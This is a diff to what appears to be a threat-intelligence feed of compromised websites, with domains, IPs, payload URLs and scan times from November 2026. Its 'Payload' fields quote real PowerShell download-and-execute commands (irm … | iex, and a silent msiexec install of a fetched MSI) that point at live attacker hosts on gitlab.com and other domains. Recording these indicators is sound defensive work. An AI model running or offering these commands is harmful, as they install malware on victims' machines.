@@ -1,5 +1,85 @@
 [
   {
+    "UrlDomain": "airlex.es",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "217.160.0.145"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx270zeh05ys0omlc6d43o6j",
+    "ScannedAt": "2026-11-29T18:49:22.527000+00:00"
+  },
+  {
+    "UrlDomain": "shoppingdaceramica.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "191.6.211.72"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx26zv4z05ww0omlndva7vub",
+    "ScannedAt": "2026-11-29T18:48:30.359000+00:00"
+  },
+  {
+    "UrlDomain": "malak-international.co.uk",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "139.59.168.247"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx26ubh405pt0oml09bz632w",
+    "ScannedAt": "2026-11-29T18:44:11.609000+00:00"
+  },
+  {
+    "UrlDomain": "dev.uniformsbyplanett.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "192.185.48.171"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx26hcgn05dl0omltj3w1855",
+    "ScannedAt": "2026-11-29T18:34:06.357000+00:00"
+  },
+  {
     "UrlDomain": "plantasmedicinalespara.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -5076,126 +5156,5 @@
     ],
     "ReportId": "cmwv2awoh0c040nmlb3t1x1r7",
     "ScannedAt": "2026-11-24T19:02:44.216000+00:00"
-  },
-  {
-    "UrlDomain": "eastwoodchurch.com",
-    "DeliveryUrl": [
-      "img-codes-cloude.info",
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/3f5a6d13ba8f4f3d"
-    ],
-    "IP": [
-      "160.153.0.207"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3f5a6d13ba8f4f3d')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/3f5a6d13ba8f4f3d"
-    ],
-    "ReportId": "cmwv1x36l0b8l0nmlxoggkbf7",
-    "ScannedAt": "2026-11-24T18:51:59.509000+00:00"
-  },
-  {
-    "UrlDomain": "save-money-explore-future.netlify.app",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/ki9ao4wpdn/3d32e71b41be6ac2"
-    ],
-    "IP": [
-      "63.176.8.218"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/ki9ao4wpdn/3d32e71b41be6ac2')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/ki9ao4wpdn/3d32e71b41be6ac2"
-    ],
-    "ReportId": "cmwv1s4cm0azn0nmlkv8b9b53",
-    "ScannedAt": "2026-11-24T18:48:07.730000+00:00"
-  },
-  {
-    "UrlDomain": "snocapdrivein.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "192.241.159.152"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads"
-    ],
-    "ReportId": "cmwv1qxno0ayg0nmlh2cufokm",
-    "ScannedAt": "2026-11-24T18:47:12.299000+00:00"
-  },
-  {
-    "UrlDomain": "finomes.com",
-    "DeliveryUrl": [
-      "dakiloifhsnuukka.com",
-      "undatepu.com"
-    ],
-    "PayloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "IP": [
-      "93.127.179.230"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "ReportId": "cmwv1pfr90awr0nmllw1gkrif",
-    "ScannedAt": "2026-11-24T18:46:02.559000+00:00"
-  },
-  {
-    "UrlDomain": "www.berlinabodyworks.com.au",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "103.73.65.63"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads"
-    ],
-    "ReportId": "cmwv192j40a6w0nmlj896hnz4",
-    "ScannedAt": "2026-11-24T18:33:18.921000+00:00"
-  },
-  {
-    "UrlDomain": "ridoycreative.infinityfreeapp.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://lmabagas.com/saykatproliv1/3e8978c0fb378d8a",
-      "https://lmabagas.com/saykatproliv1/249b8827a3fac502",
-      "https://lmabagas.com/saykatproliv1/32aa3d6793f509a2"
-    ],
-    "IP": [
-      "185.27.134.55"
-    ],
-    "Related": [
-      {
-        "Value": "fingerprint-veri.info",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmwv18snu0a6b0nmlpoa09xzd",
-    "ScannedAt": "2026-11-24T18:33:06.136000+00:00"
   }
 ]
